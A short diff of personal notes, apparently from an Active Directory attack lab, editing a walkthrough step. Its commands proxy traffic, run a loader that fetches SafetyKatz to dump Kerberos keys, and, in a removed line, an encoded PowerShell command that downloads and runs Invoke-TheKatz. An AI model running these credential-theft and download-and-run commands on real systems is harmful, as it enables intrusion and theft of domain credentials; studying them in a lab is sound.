@@ -31,11 +31,10 @@ $null | winrs -r:dcorp-mgmt "netsh interface portproxy add v4tov4 listenport=808
 $null | winrs -r:dcorp-mgmt "cmd /c C:\Users\Public\Loader.exe -path http://127.0.0.1:8080/SafetyKatz.exe sekurlsa::evasive-keys exit"
 ```
 
+![[Pasted image 20260824125835.png]]
+
 **• Escalate privilege to DA by abusing derivative local admin through dcorp-adminsrv.On dcorp-adminsrv, tackle application allowlisting using:** 
 	**– Gaps in Applocker rules.** 
 	**– Disable Applocker by modifying GPO applicable to dcorp-adminsrv**
 
 
-```
-winrs -r:dcorp-mgmt "powershell -EncodedCommand aQBlAHgAIAAoAE4AZQB3AC0ATwBiAGoAZQBjAHQAIABTAHkAcwB0AGUAbQAuAE4ARQBUAC4AVwBlAGIAQwBsAGkAZQBuAHQAKQAuAEQAbwB3AG4AbABvAGEAZABTAHQAcgBpAG4AZwAoACcAaAB0AHQAcAA6AC8ALwAxADcAMgAuADEANgAuADEAMAAwAC4ANgA4AC8ASQBuAHYAbwBrAGUALQBUAGgAZQBLAGEAdAB6AC4AcABzADEAJwApADsAIABJAG4AdgBvAGsAZQAtAFQAaABlAEsAYQB0ACAALQBDAG8AbQBtAGEAbgBkACAAJwBzAGUAawB1AHIAbABzAGEAOgA6AGUAawBlAHkAcwAnAA=="
-```
